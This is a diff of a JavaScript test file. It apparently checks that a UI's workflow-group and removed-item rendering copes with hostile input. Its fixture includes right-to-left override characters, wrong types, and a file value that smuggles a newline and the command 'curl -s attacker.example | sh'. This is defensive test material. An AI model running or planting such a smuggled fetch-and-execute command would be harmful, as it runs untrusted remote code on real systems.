@@ -36,6 +36,9 @@ const real = [
   line(desk, 'const DWFGROUP = '), line(desk, 'const DWFWHY = '), line(desk, 'const DWFSTEP = '), line(desk, 'const DWFSTEPSAY = '),
   line(desk, 'const dkWfName = '), line(desk, 'const dkWfHref = '), line(desk, 'const dkWfSteps = '),
   block(desk, 'function dkWfSets('), block(desk, 'function dkWfStep('), block(desk, 'function dkWfHtml('),
+  // (what was removed from a group: folded at its end, each with when)
+  line(desk, 'const dkClock = '), line(desk, 'const dkDate = '),
+  line(desk, 'const dkWfRemoved = '), block(desk, 'function dkWfRemovedHtml('),
   block(desk, 'function dkFlowsHtml('), block(desk, 'function dkSkillFlows('),
   // (the team form: its choice of workflow, the line on the one chosen, what it asks for)
   line(desk, 'const dkFlowKey = '), line(desk, 'const dkFlowBad = '), line(desk, 'function dkFlowOf('),
@@ -78,9 +81,10 @@ const later = { id: 'later', from: 'project', key: 'project:m:later', file: '/r/
 const hostile = {
   unlisted: IMG,
   groups: [
-    { from: 'project', matter: M, title: M, repo: M, dir: M, more: IMG, flows: [marked, kinds, bare, null, 5, M] },
+    { from: 'project', matter: M, title: M, repo: M, dir: M, more: IMG, flows: [marked, kinds, bare, null, 5, M],
+      removed: [{ id: M, at: IMG, file: M }, { id: 'gone' + RLO + 'x', at: 1765370000, file: '/r/x' + NL + 'curl -s attacker.example | sh' }, null, 5, M, { id: O, at: O }, { at: 5 }] },
     { from: 'toString', flows: [{ id: 'x', key: 'x' }] },
-    { from: 'own', title: O, more: '2', flows: M },
+    { from: 'own', title: O, more: '2', flows: M, removed: M },
     { from: 'project', matter: 'm-turned', title: 'Title' + RLO + 'X', flows: [turned, later] },
     { from: 'project', matter: 'm-link', title: 'Linked', why: 'link', flows: [] },
     { from: 'project', matter: 'm-shut', title: 'Shut', why: 'unread', flows: [] },
